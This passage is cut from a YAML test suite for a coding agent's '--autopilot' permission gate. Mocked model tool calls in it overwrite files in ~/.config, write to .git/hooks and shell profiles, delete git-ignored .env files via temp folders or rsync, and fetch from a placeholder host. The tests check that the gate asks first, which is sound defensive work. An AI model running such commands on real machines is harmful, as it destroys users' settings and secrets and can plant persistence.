-s -K ~/.config/curlrc https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -qO- https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -O vendor/a https://x.invalid/a || true" } } }, { tool_use: { name: bash, input: { command: "false && wget -P vendor https://x.invalid/.a || true" } } }, { tool_use: { name: bash, input: { command: "false && tar -czf all.tgz -C ~/.config tool || true" } } }, { tool_use: { name: bash, input: { command: "false && tar tzf a.tgz -C ~/.config || true" } } }, { tool_use: { name: bash, input: { command: "false && tar -xzf a.tgz -C vendor --strip-components=1 || true" } } }, { tool_use: { name: bash, input: { command: "false && tar xzf a.tgz -C /tmp || true" } } }, { tool_use: { name: bash, input: { command: "sort -o list list && test \"$(head -1 list)\" = a" } } }, { tool_use: { name: bash, input: { command: "sort ~/.config/tool/a > sorted" } } }, { tool_use: { name: bash, input: { command: "tar -cf all.tar -C ~/.config tool && mkdir out && tar -xf all.tar -C out && test -e out/tool/a" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al103-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.bashrc"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.profile"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it may write to a settings file in your home folder, whose name Zest can't read: ~/.ssh/$X"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool"]
+            "$.entries[1].body.messages[2].content[10].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.bashrc"]
+            "$.entries[1].body.messages[2].content[11].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[12].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks"]
+            "$.entries[1].body.messages[2].content[13].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[14].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.ssh"]
+            "$.entries[1].body.messages[2].content[15].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zshrc"]
+            "$.entries[1].body.messages[2].content[16].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[17].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.zsh_history"]
+            "$.entries[1].body.messages[2].content[18].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks/pre-commit"]
+            "$.entries[1].body.messages[2].content[19].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool/a"]
+            "$.entries[1].body.messages[2].content[20].content": ["autopilot asks: it's too long or too nested for Zest to check"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[21].is_error"
+            - "$.entries[1].body.messages[2].content[22].is_error"
+            - "$.entries[1].body.messages[2].content[23].is_error"
+            - "$.entries[1].body.messages[2].content[24].is_error"
+            - "$.entries[1].body.messages[2].content[25].is_error"
+            - "$.entries[1].body.messages[2].content[26].is_error"
+            - "$.entries[1].body.messages[2].content[27].is_error"
+            - "$.entries[1].body.messages[2].content[28].is_error"
+            - "$.entries[1].body.messages[2].content[29].is_error"
+            - "$.entries[1].body.messages[2].content[30].is_error"
+            - "$.entries[1].body.messages[2].content[31].is_error"
+            - "$.entries[1].body.messages[2].content[32].is_error"
+            - "$.entries[1].body.messages[2].content[33].is_error"
+            - "$.entries[1].body.messages[2].content[34].is_error"
+            - "$.entries[1].body.messages[2].content[35].is_error"
+            - "$.entries[1].body.messages[2].content[36].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al103-${run.id}/home/.config/tool/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-104-find-writes-what-it-finds
+    name: "under --autopilot a write that a find runs on what it finds, with -exec, -execdir or -ok, is judged by the folders the find starts at, so one that starts in a settings folder, in .git/hooks, or at the home folder itself asks, also in a shell string, while the same in the project runs"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/home/.config/tool/a.toml", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/home/notes/n.toml", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/.git/hooks/pre-commit", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/conf/b.toml", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/conf/c.toml", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al104-${run.id}/proj/new", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; find ~/.config -name '*.toml' -exec sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; find ~/.config/tool -type f -exec sed -i.b s/kept/lost/ {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; find conf \"$HOME/.config\" -name '*.toml' -exec sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; find ~/.config -name '*.toml' -execdir sed -i.b s/kept/lost/ {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; find ~/.config -name '*.toml' -ok sed -i.b s/kept/lost/ {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; find ~/.config -name '*.toml' -exec tee {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; find ~/.config -name '*.toml' -exec cp new {} \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; find ~/.config -name '*.toml' -exec cp {} {}.bak \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; find ~/.config -name '*.toml' -exec truncate -s 0 {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; find ~/.config -name '*.toml' -exec env LC_ALL=C sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-11; find ~/.config -name '*.toml' -exec sh -c 'sed -i.b s/kept/lost/ \"{}\"' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-12; find ~/.config -name '*.toml' -exec sh -c 'echo x > {}' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-13; cd ~/.config && find . -name '*.toml' -exec sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-14; find .git/hooks -type f -exec sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "touch asked-15; find .git/hooks -type f -exec cp new {}.new \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-16; find ~ -name '*.toml' -exec sed -i.b s/kept/lost/ {} +" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "find conf -name '*.toml' -exec sed -i.b s/kept/lost/ {} + && grep -q lost conf/b.toml" } } }, { tool_use: { name: bash, input: { command: "find . -name 'c.toml' -exec cp new {} \\; && grep -q kept conf/c.toml" } } }, { tool_use: { name: bash, input: { command: "find conf -name '*.toml' -exec cp {} {}.bak \\; && test -e conf/b.toml.bak" } } }, { tool_use: { name: bash, input: { command: "find conf -name 'c.toml' -exec sh -c 'echo x > \"{}\"' \\; && grep -q x conf/c.toml" } } }, { tool_use: { name: bash, input: { command: "find ~/notes -name '*.toml' -exec sed -i.b s/kept/lost/ {} + && grep -q lost ~/notes/n.toml" } } }, { tool_use: { name: bash, input: { command: "find ~/.config -name '*.toml' -exec grep -q kept {} +" } } }, { tool_use: { name: bash, input: { command: "mkdir out && find ~/.config -name '*.toml' -exec cp {} out/ \\; && test -e out/a.toml" } } }, { tool_use: { name: bash, input: { command: "find .git/hooks -type f -exec cp {} out/ \\; && test -e out/pre-commit" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al104-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config/tool"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config.bak"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[10].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[11].content": ["autopilot asks: it writes to a settings file in your home folder: ~/.config"]
+            "$.entries[1].body.messages[2].content[12].content": ["autopilot asks: it writes to a settings file in your home folder: ."]
+            "$.entries[1].body.messages[2].content[13].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks"]
+            "$.entries[1].body.messages[2].content[14].content": ["autopilot asks: it writes a git hook or a repository's git config: .git/hooks/{}.new"]
+            "$.entries[1].body.messages[2].content[15].content": ["autopilot asks: it may write to a settings file in your home folder: ~"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[16].is_error"
+            - "$.entries[1].body.messages[2].content[17].is_error"
+            - "$.entries[1].body.messages[2].content[18].is_error"
+            - "$.entries[1].body.messages[2].content[19].is_error"
+            - "$.entries[1].body.messages[2].content[20].is_error"
+            - "$.entries[1].body.messages[2].content[21].is_error"
+            - "$.entries[1].body.messages[2].content[22].is_error"
+            - "$.entries[1].body.messages[2].content[23].is_error"
+            - "$.entries[1].body.messages[2].content[24].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al104-${run.id}/home/.config/tool/a.toml" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al104-${run.id}/proj/.git/hooks/pre-commit" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-105-files-moved-into-a-temporary-folder
+    name: "under --autopilot a command that moved something into its own temporary file or folder, with mv, also with -t, or with rsync --remove-source-files, asks before it deletes it, also when the delete is in a trap that comes first, while replacing a file with the temporary one, copying into the folder, and moving files within it run"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/.gitignore", ".env\ndata/\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/app/.env", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/data/d", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/vendor/lib/.git/HEAD", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/vendor/lib/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al105-${run.id}/proj/f", "old\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; tmp=$(mktemp -d); trap 'rm -rf \"$tmp\"' EXIT; mv app/.env \"$tmp/\"; true" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; set -e; tmp=$(mktemp -d); trap 'rm -rf \"$tmp\"' EXIT; mv app/.env \"$tmp/\"; false; mv \"$tmp/.env\" app/.env" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; tmp=$(mktemp -d); mv app/.env \"$tmp/\"; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; tmp=$(mktemp); mv app/.env \"$tmp\"; rm -f \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; tmp=$(mktemp -d); mv data \"$tmp/data\"; rm -rf \"$tmp/data\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; tmp=$(mktemp -d); mv -t \"$tmp\" data; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; tmp=$(mktemp -d); mv --target-directory=\"$tmp\" data; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; tmp=$(mktemp -d); mv vendor/lib \"$${tmp}\"/; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; tmp=$(mktemp -d); rsync -a --remove-source-files data/ \"$tmp/\"; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; tmp=$(mktemp -d); keep=\"$tmp/keep\"; mv data \"$keep\"; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-11; tmp=$(mktemp -d); env mv data \"$tmp/\"; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-12; tmp=$(mktemp -d); find data -type f -exec mv {} \"$tmp/\" \\;; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "touch asked-13; tmp=$(mktemp -d); save() { mv data \"$tmp/\"; }; save; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp); trap 'rm -f \"$tmp\"' EXIT; echo new > \"$tmp\"; mv \"$tmp\" f; grep -q new f" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp -d); trap 'rm -rf \"$tmp\"' EXIT; cp app/.env \"$tmp/\"; test -e \"$tmp/.env\"" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp -d); echo x > \"$tmp/a\"; mkdir \"$tmp/out\"; mv \"$tmp/a\" \"$tmp/out/\"; mv \"$tmp/out/a\" \"$tmp/b\"; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp -d); rsync -a data/ \"$tmp/\"; rm -rf \"$tmp\"; test -e data/d" } } }, { tool_use: { name: bash, input: { command: "one=$(mktemp -d); two=$(mktemp -d); echo x > \"$one/a\"; mv \"$one/a\" \"$two/\"; rm -rf \"$one\" \"$two\"" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp -d); mkdir other; mv f other/; rm -rf \"$tmp\"" } } }, { tool_use: { name: bash, input: { command: "tmp=$(mktemp -d); mkdir \"$tmp/in\"; echo x > \"$tmp/in/a\"; find \"$tmp/in\" -type f -exec mv {} \"$tmp/\" \\;; test -e \"$tmp/a\"; rm -rf \"$tmp\"" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al105-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp/.env\""]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp/data\""]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[9].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[10].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[11].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+            "$.entries[1].body.messages[2].content[12].content": ["autopilot asks: it deletes a path Zest can't read: \"$tmp\""]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[13].is_error"
+            - "$.entries[1].body.messages[2].content[14].is_error"
+            - "$.entries[1].body.messages[2].content[15].is_error"
+            - "$.entries[1].body.messages[2].content[16].is_error"
+            - "$.entries[1].body.messages[2].content[17].is_error"
+            - "$.entries[1].body.messages[2].content[18].is_error"
+            - "$.entries[1].body.messages[2].content[19].is_error"
+            - "$.entries[1].body.messages[2].content[20].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al105-${run.id}/proj/app/.env" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al105-${run.id}/proj/data/d" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-2
+        do: files.read
+        with: { root: hostile, path: "al105-${run.id}/proj/vendor/lib/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-106-rsync-filters-are-no-dry-run
+    name: "under --autopilot an rsync filter or another option's value with an n in it isn't taken for a dry run, so rsync --delete or --remove-source-files with it asks for files that git ignores and for a nested repository, while a real dry run beside a filter runs"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/.gitignore", ".env\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/src/s", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/app/.env", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/app/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/vendor/lib/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/vendor/lib/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-6
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/vendor/lib/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-7
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al106-${run.id}/proj/vendor/lib/a", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; rsync -a --delete -f '- node_modules' src/ app/" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; rsync -a --delete -f'- node_modules' src/ app/" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; rsync -a --delete --filter '- node_modules' src/ app/" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; rsync -a --delete -f '- node_modules' src/ vendor/" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; rsync -a --delete --filter '- node_modules' src/ vendor/" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; rsync -a --remove-source-files -f '- node_modules' vendor/ docs/" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; rsync -a --delete -e 'ssh -n' --exclude -n src/ app/" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; note=v; rsync -a$note --delete src/ app/" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; rsync -a\"$(printf v)\" --delete src/ app/" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "rsync -a --delete --filter '- node_modules' -n src/ app/ && test -e app/.env" } } }, { tool_use: { name: bash, input: { command: "rsync -avn --delete -f '- node_modules' src/ vendor/ && test -e vendor/lib/a" } } }, { tool_use: { name: bash, input: { command: "rsync -a --delete src/ app/ --dry-run && test -e app/.env" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al106-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/lib"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/lib"]
+            "$.entries[1].body.messages[2].content[5].content": ["autopilot asks: it deletes a folder that is its own git repository, which /undo can't bring back: vendor/lib"]
+            "$.entries[1].body.messages[2].content[6].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+            "$.entries[1].body.messages[2].content[7].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+            "$.entries[1].body.messages[2].content[8].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/.env"]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[9].is_error"
+            - "$.entries[1].body.messages[2].content[10].is_error"
+            - "$.entries[1].body.messages[2].content[11].is_error"
+            - "$.entries[1].body.messages[2].content[12].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al106-${run.id}/proj/app/.env" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al106-${run.id}/proj/app/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-2
+        do: files.read
+        with: { root: hostile, path: "al106-${run.id}/proj/vendor/lib/.git/HEAD" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-3
+        do: files.read
+        with: { root: hostile, path: "al106-${run.id}/proj/vendor/lib/a" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-107-find-copies-into-the-current-folder
+    name: "under --autopilot copying or linking what a find finds in a settings folder into the project's current folder runs, while a find that writes over what it finds there asks"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/home/.config/tool/a.toml", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/home/fonts/b.ttf", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al107-${run.id}/proj/conf/new", "kept\n"] }
